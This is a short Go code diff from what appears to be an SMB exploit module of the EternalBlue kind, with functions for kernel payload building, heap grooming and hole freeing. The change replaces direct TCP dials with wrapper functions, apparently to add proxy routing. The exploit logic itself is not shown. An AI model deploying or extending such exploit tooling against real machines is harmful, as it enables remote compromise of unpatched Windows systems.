@@ -195,7 +195,7 @@ func makeKernelUserPayload(sc []byte) []byte {
 }
 
 func smb1AnonymousConnectIPC(address string) (*smbHeader, net.Conn, error) {
-	conn, err := net.DialTimeout("tcp", address, 10*time.Second)
+	conn, err := common.WrapperTcpWithTimeout("tcp", address, 10*time.Second)
 	if err != nil {
 		return nil, nil, fmt.Errorf("failed to connect host: %s", err)
 	}
@@ -859,7 +859,7 @@ func makeSMB1EchoPacket(treeID, userID uint16) []byte {
 }
 
 func smb1FreeHole(address string, start bool) (net.Conn, error) {
-	conn, err := net.Dial("tcp", address)
+	conn, err := common.WrapperTCP("tcp", address, &net.Dialer{}) // 保持原 net.Dial 无显式超时语义
 	if err != nil {
 		return nil, fmt.Errorf("failed to connect host: %s", err)
 	}
@@ -987,7 +987,7 @@ func smb2Grooms(address string, grooms int) ([]net.Conn, error) {
 		}
 	}()
 	for i := 0; i < grooms; i++ {
-		conn, err := net.Dial("tcp", address)
+		conn, err := common.WrapperTCP("tcp", address, &net.Dialer{}) // 保持原 net.Dial 无显式超时语义
 		if err != nil {
 			return nil, fmt.Errorf("failed to connect target: %s", err)
 		}
